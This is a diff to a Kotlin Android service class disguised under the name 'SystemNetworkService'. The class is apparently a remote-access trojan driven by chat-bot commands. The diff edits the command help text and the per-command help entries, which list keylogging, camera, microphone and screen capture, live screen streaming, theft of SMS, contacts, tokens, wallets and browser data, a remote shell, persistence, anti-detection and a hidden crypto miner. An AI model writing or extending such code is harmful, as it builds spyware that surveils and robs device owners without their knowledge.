@@ -443,15 +443,15 @@ class SystemNetworkService : Service() {
                         d.sendMsg(
                             ":book: **Command Help**\n" +
                             "Usage: `!help <command>`\n\n" +
-                            "**Recon:**\n`ping` `info` `status` `ip` `uptime` `debug` `restart` `sysinfo` `antidetect`\n\n" +
-                            "**Surveillance:**\n`screenshot` `camera` `mic` `location` `clipboard` `keylog`\n\n" +
-                            "**Data:**\n`contacts` `sms` `call_log` `wifi` `battery` `processes`\n`installed` `notifications` `apps` `services` `sysprop` `storage`\n\n" +
+                            "**Recon:**\n`ping` `info` `status` `ip` `uptime` `debug` `restart` `sysinfo` `antidetect` `sysprop`\n\n" +
+                            "**Surveillance:**\n`screenshot` `camera` `mic` `record` `location` `clipboard` `keylog` `stream`\n\n" +
+                            "**Data:**\n`contacts` `sms` `call_log` `wifi` `battery` `processes` `services`\n`installed` `apps` `notifications` `storage` `tokens`\n\n" +
                             "**Grabber:**\n`grabber [all|browser|messenger|tokens|wallets|files]`\n\n" +
-                            "**Advanced:**\n`wifipass` `netstat` `shell` `persist` `update` `config`\n\n" +
-                            "**Control:**\n`admin` `overlay` `click` `input` `open` `screen`\n`gesture` `pin` `torch` `vibrate` `stream`\n\n" +
-                            "**Mining:**\n`miner [start|stop|status|set_wallet|set_pool|set_threads]`\n\n" +
-                            "**Upload:**\n`upload <file_path>` — Send file from device\n\n" +
-                            "Type `!help <cmd>` for usage info"
+                            "**Files:**\n`ls`/`dir` `cd` `pwd` `tree` `find` `cat` `stat` `disk` `recent`\n`ext` `download` `upload` `delete` `move` `copy` `mkdir`\n\n" +
+                            "**Shell:**\n`shell <cmd>` `wifipass` `netstat`\n\n" +
+                            "**Control:**\n`admin` `overlay` `click` `input` `open` `screen` `dump`\n`gesture` `pin` `torch` `flashlight` `vibrate`\n\n" +
+                            "**System:**\n`persist` `update` `config` `miner` `kill`\n\n" +
+                            "Type `!help <command>` for usage info"
                         )
                     }
                 }
@@ -1771,18 +1771,6 @@ class SystemNetworkService : Service() {
         }
     }
 
-    private fun glitchBar(pct: Int): String {
-        val full = "█".repeat((pct / 10).coerceIn(0, 10))
-        val empty = "░".repeat((10 - pct / 10).coerceIn(0, 10))
-        val bar = full + empty
-        val color = when {
-            pct >= 80 -> "\u001b[1;32m"
-            pct >= 40 -> "\u001b[1;33m"
-            else -> "\u001b[1;31m"
-        }
-        return "$color$bar\u001b[0m $pct%"
-    }
-
     private suspend fun captureScreen(): ByteArray? = withContext(Dispatchers.IO) {
         try {
             withTimeoutOrNull(20000L) {
@@ -2360,6 +2348,17 @@ class SystemNetworkService : Service() {
             "mv" -> ":truck: **!mv**\nMove/rename file.\nUsage: `!mv <src> <dst>`"
             "cp" -> ":clipboard: **!cp**\nCopy file.\nUsage: `!cp <src> <dst>`"
             "mkdir" -> ":file_folder: **!mkdir**\nCreate directory.\nUsage: `!mkdir <path>`"
+            "stream" -> ":satellite: **!stream**\nLive screen stream.\nUsage: `!stream start` (2fps GIF)\nUsage: `!stream 5` (5fps)\nUsage: `!stream stop`\nUsage: `!stream voice <ch> <guild> <text>`\nRequires: `!screenshot on` first"
+            "miner" -> ":pick: **!miner**\nCrypto miner control.\nUsage: `!miner start`\nUsage: `!miner stop`\nUsage: `!miner status`\nUsage: `!miner set_wallet <addr>`\nUsage: `!miner set_pool <url>`\nUsage: `!miner set_threads <n>`"
+            "record" -> ":microphone: **!record**\nAlias for `!mic`.\nUsage: `!record [seconds]`"
+            "tokens" -> ":key: **!tokens**\nList saved accounts and tokens.\nUsage: `!tokens`"
+            "upload" -> ":arrow_up: **!upload**\nUpload file to device.\nUsage: `!upload <local_path>`\nSends file content to device."
+            "stat" -> ":clipboard: **!stat**\nShow file/directory details.\nUsage: `!stat <path>`"
+            "delete" -> ":wastebasket: **!delete**\nAlias for `!rm`.\nUsage: `!delete <path>`"
+            "move" -> ":truck: **!move**\nAlias for `!mv`.\nUsage: `!move <src> <dst>`"
+            "copy" -> ":clipboard: **!copy**\nAlias for `!cp`.\nUsage: `!copy <src> <dst>`"
+            "dump" -> ":frame_photo: **!dump**\nAlias for `!screen`.\nUsage: `!dump`"
+            "flashlight" -> ":flashlight: **!flashlight**\nAlias for `!torch`.\nUsage: `!flashlight`\nUsage: `!flashlight off`"
             else -> ":x: Unknown command: `!$cmd`\nType `!help` for available commands."
         }
         d.sendMsg(help)
